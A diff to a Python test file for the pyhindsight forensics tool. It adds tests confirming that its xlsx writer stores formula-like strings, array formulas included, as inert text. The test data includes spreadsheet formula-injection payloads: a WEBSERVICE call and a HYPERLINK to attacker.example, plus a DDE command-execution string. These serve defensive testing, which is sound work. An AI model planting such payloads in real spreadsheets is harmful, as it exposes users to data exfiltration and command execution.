@@ -1,10 +1,12 @@
 import datetime
 import io
 import unittest
+import zipfile
 
 import openpyxl
+import xlsxwriter
 
-from pyhindsight.analysis import AnalysisSession
+from pyhindsight.analysis import AnalysisSession, NoneSafeWorksheet
 from pyhindsight.browsers.webbrowser import WebBrowser
 
 UTC = datetime.timezone.utc
@@ -15,6 +17,9 @@ PAYLOADS = [
     '=WEBSERVICE("http://attacker.example/")',
     "=cmd|'/c calc'!A1",
     '=1+1',
+    # xlsxwriter writes "{=...}" as an array formula even with strings_to_formulas off.
+    '{=1+1}',
+    '{=HYPERLINK("http://attacker.example/","click")}',
 ]
 
 
@@ -75,6 +80,69 @@ class TestXlsxFormulaText(unittest.TestCase):
             for payload in PAYLOADS:
                 with self.subTest(sheet=sheet, payload=payload):
                     self.assertIn(payload, values)
+
+
+class TestWriteFormulaText(unittest.TestCase):
+    """NoneSafeWorksheet.write() keeps formula-like strings as text.
+
+    Uses the workbook options generate_excel() uses. With those, the only string
+    write() would still make a formula is one that starts with "{=" and ends with "}"
+    (an array formula); "=..." is covered by strings_to_formulas being off.
+    """
+
+    def _write(self, values):
+        buffer = io.BytesIO()
+        workbook = xlsxwriter.Workbook(
+            buffer, {'in_memory': True, 'strings_to_urls': False, 'strings_to_formulas': False})
+        workbook.worksheet_class = NoneSafeWorksheet
+        worksheet = workbook.add_worksheet('Sheet')
+        for col, value in enumerate(values):
+            worksheet.write(0, col, value)
+        workbook.close()
+        buffer.seek(0)
+        with zipfile.ZipFile(buffer) as archive:
+            sheet_xml = archive.read('xl/worksheets/sheet1.xml').decode('utf-8')
+        buffer.seek(0)
+        row = next(openpyxl.load_workbook(buffer)['Sheet'].iter_rows(max_col=len(values)))
+        return sheet_xml, row
+
+    def assertText(self, value):
+        sheet_xml, (cell,) = self._write([value])
+        self.assertNotIn('<f', sheet_xml)
+        self.assertEqual('s', cell.data_type)
+        self.assertEqual(value, cell.value)
+
+    def test_array_formula_is_text(self):
+        for value in ('{=1+1}', '{=SUM(A1:A2)}', '{=}', '{=HYPERLINK("http://x.example/")}'):
+            with self.subTest(value=value):
+                self.assertText(value)
+
+    def test_leading_equals_stays_text(self):
+        for value in ('=1+1', '=HYPERLINK("http://x.example/")', "=cmd|'/c calc'!A1"):
+            with self.subTest(value=value):
+                self.assertText(value)
+
+    def test_near_misses_stay_text(self):
+        for value in ('{=1+1', '{ =1+1}', 'x{=1+1}', '{1+1}'):
+            with self.subTest(value=value):
+                self.assertText(value)
+
+    def test_urls_and_numeric_strings_stay_text(self):
+        for value in ('http://example.com/', 'mailto:a@example.com', '123', '1e5'):
+            with self.subTest(value=value):
+                self.assertText(value)
+
+    def test_long_array_formula_is_truncated_with_marker(self):
+        value = '{=' + 'A' * NoneSafeWorksheet.MAX_CELL_LENGTH + '}'
+        sheet_xml, (cell,) = self._write([value])
+        self.assertNotIn('<f', sheet_xml)
+        self.assertEqual(NoneSafeWorksheet.MAX_CELL_LENGTH, len(cell.value))
+        self.assertTrue(cell.value.endswith(NoneSafeWorksheet.TRUNCATION_SUFFIX))
+
+    def test_other_types_unchanged(self):
+        _, row = self._write([42, 1.5, None, '', True, 'plain'])
+        self.assertEqual([42, 1.5, None, None, True, 'plain'], [cell.value for cell in row])
+        self.assertEqual(['n', 'n', 'n', 'n', 'b', 's'], [cell.data_type for cell in row])
 
 
 if __name__ == '__main__':
